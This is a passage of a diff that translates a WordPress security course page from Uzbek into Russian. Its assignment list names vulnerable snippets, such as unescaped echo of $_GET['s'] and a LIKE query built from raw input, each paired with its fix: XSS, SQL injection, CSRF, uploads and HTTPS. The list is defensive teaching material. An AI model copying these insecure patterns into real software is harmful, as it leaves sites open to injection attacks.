-   "Kitob qidiruvi: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> — SQLi va <code>$wpdb-&gt;esc_like()</code> + prepare bilan tuzatish; sayt: kutubxona.",
-   "Izohlar formasi: stored XSS (esc_html va wp_kses_post farqi); sayt: blog.",
-   "Admin sozlamalar formasi nonce’siz — CSRF va tuzatish; sayt: restoran.",
-   "Bron o‘chirish havolasi (<code>?delete=ID</code>) — nonce va current_user_can bilan himoyalash; sayt: mehmonxona.",
-   "Profil maydoni (veb-sayt manzili) — <code>esc_url()</code> va javascript: sxemasi; sayt: talabalar portali.",
-   "Login sahifasi: brute force tahlili — Limit Login + 2FA sozlash va hisob-kitob (parol entropiyasi); sayt: universitet.",
-   "AJAX ishlov beruvchi (<code>wp_ajax_</code>) — nonce va huquq tekshiruvi; sayt: onlayn do‘kon savati.",
-   "Fayl yuklash formasi — fayl turini tekshirish (<code>wp_check_filetype</code>) va uploads’da PHP’ni taqiqlash; sayt: rezyume portali.",
-   "Shortcode atributi chiqishi — <code>esc_attr()</code> va reflected XSS; sayt: sayohat agentligi.",
-   "Maxsus jadvaldan hisobot — ID bo‘yicha SQLi, <code>absint</code> + prepare; sayt: klinika navbatlari.",
-   "HTTP’dan HTTPS’ga ko‘chirish rejasi: aralash kontent, 301, FORCE_SSL_ADMIN, HSTS; sayt: hokimlik axborot portali."]
+  ["Страница результатов поиска: <code>echo $_GET['s']</code> — отражённая XSS и её исправление; сайт: новостной портал.",
+   "Поиск книг: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> — SQLi и исправление через <code>$wpdb-&gt;esc_like()</code> + prepare; сайт: библиотека.",
+   "Форма комментариев: хранимая XSS (разница между esc_html и wp_kses_post); сайт: блог.",
+   "Форма настроек админки без nonce: CSRF и исправление; сайт: ресторан.",
+   "Ссылка удаления брони (<code>?delete=ID</code>): защита с помощью nonce и current_user_can; сайт: гостиница.",
+   "Поле профиля (адрес сайта): <code>esc_url()</code> и схема javascript:; сайт: студенческий портал.",
+   "Страница входа: анализ брутфорса — настройка Limit Login + 2FA и расчёт (энтропия пароля); сайт: университет.",
+   "AJAX-обработчик (<code>wp_ajax_</code>): проверка nonce и прав; сайт: корзина интернет-магазина.",
+   "Форма загрузки файлов: проверка типа файла (<code>wp_check_filetype</code>) и запрет PHP в uploads; сайт: портал резюме.",
+   "Вывод атрибута шорткода: <code>esc_attr()</code> и отражённая XSS; сайт: туристическое агентство.",
+   "Отчёт из пользовательской таблицы: SQLi по ID, <code>absint</code> + prepare; сайт: очередь в клинике.",
+   "План перехода с HTTP на HTTPS: смешанный контент, 301, FORCE_SSL_ADMIN, HSTS; сайт: информационный портал хокимията."]
   </script></div>
   <div class="table-wrap"><div class="cap">Критерии оценивания (индивидуальное задание)</div>
   <table><thead><tr><th>Критерий</th><th>Баллы</th></tr></thead><tbody>
@@ -1455,7 +1455,7 @@ $$('.w-flip').forEach(function(w){
   var data=readJSON(w); if(!data) return; shell(w,'Ключевые понятия','Нажмите на карточку, чтобы увидеть определение');
   var g=el('div','flip-grid'); w.appendChild(g); var opened=0;
   data.forEach(function(d){ var f=el('div','flip','<div class="fi"><div class="ff"><b>'+d.t+'</b><small>нажмите — определение</small></div><div class="fbk">'+d.d+'</div></div>'); f.tabIndex=0; f.setAttribute('role','button');
-    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' ochildi';} }
+    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' открыто';} }
     f.addEventListener('click',tog); f.addEventListener('keydown',function(e){ if(e.key==='Enter'||e.key===' '){e.preventDefault();tog();} }); g.appendChild(f); });
   var row=el('div','row'); row.style.marginTop='14px'; var a=el('button','btn sm','Развернуть все'), b=el('button','btn sm','Свернуть все'), s=el('button','btn sm','↻ Перемешать'); a.type=b.type=s.type='button';
   a.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.add('on');});}; b.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.remove('on');});}; s.onclick=function(){shuffle($$('.flip',g)).forEach(function(f){g.appendChild(f);});};
@@ -1578,7 +1578,7 @@ Array.prototype.forEach.call(blocks,function(w,wi){
   head.innerHTML='<span class="w-badge">Опыты</span><span class="w-title">'+esc(w.dataset.title||'Попробуйте и объясните')+'</span><span class="w-score"></span>';
   w.insertBefore(head,w.firstChild);
   var desc=document.createElement('p'); desc.className='w-desc';
-  desc.innerHTML=w.dataset.desc||'Выполните каждый опыт в программе: сначала <b>предскажите</b> результат, затем <b>понаблюдайте</b>, потом откройте <b>пояснение</b> и запишите свой вывод. Все отметки сохраняются в этом браузере.';
+  desc.innerHTML=w.dataset.desc||'Выполните каждый опыт в программе: сначала <b>предскажите</b> результат, затем <b>понаблюдайте</b>, после этого откройте <b>объяснение</b> и запишите свой вывод. Все отметки сохраняются в этом браузере.';
   head.insertAdjacentElement('afterend',desc);
   var sum=document.createElement('div'); sum.className='tr-sum'; sum.innerHTML='<span class="v"></span><div class="bar"><i></i></div><button class="btn sm" type="button">Развернуть все</button>'; w.appendChild(sum);
   var list=document.createElement('div'); list.className='trials'; w.appendChild(list);
